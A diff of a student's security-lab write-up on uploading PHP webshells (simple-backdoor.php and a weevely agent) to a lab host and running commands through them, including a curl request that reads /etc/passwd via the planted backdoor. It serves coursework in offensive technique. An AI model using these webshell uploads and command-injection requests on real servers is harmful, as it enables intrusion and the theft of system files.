@@ -24,7 +24,7 @@ curl 'http://10.0.5.25/upload/simple-backdoor.php?cmd=cat+/etc/passwd'
 
 ### Deliverable 2.  Investigate weevely (a tool in kali).  Create a php agent that is uniquely named, upload the agent to pippin and carry on a session similar to the one shown in the screenshot.  Provide a screenshot of your session
 * To generate a weevely agent: weevely generate [password] [path for agent to be saved] 
-* I had to redo this part to get everything to work for some reason
+* I had to redo this part to get everything to work for some reason, I also redid the curl command ```curl 'http://10.0.5.25/upload/sarah-backdoor2.php?cmd=cat+/etc/passwd'``` but I'm not sure if that helped.
 ```
 cd week8
 cp /usr/share/webshells/php/simple-backdoor.php .
@@ -56,7 +56,7 @@ whoami
 <img width="1200" alt="Deliverable 3" src="https://user-images.githubusercontent.com/60114072/200016475-b2242a5d-567a-4dd2-9476-7858b64fd38b.png">
 
 # Reflection
-This lab was pretty easy, I liked using weevely, it was simpler than putting commands into the url search bar. The only problem I had was that weevely would not work at first, I had to redo the steps from deliverble 2 twice.
+This lab was pretty easy, I liked using weevely, it was simpler than using all those + signs. The only problem I had was that weevely would not work at first, I had to redo the steps from deliverble 2 twice, I also redid the curl command ```curl 'http://10.0.5.25/upload/sarah-backdoor2.php?cmd=cat+/etc/passwd'``` but I'm not sure if that helped.
 
 
 
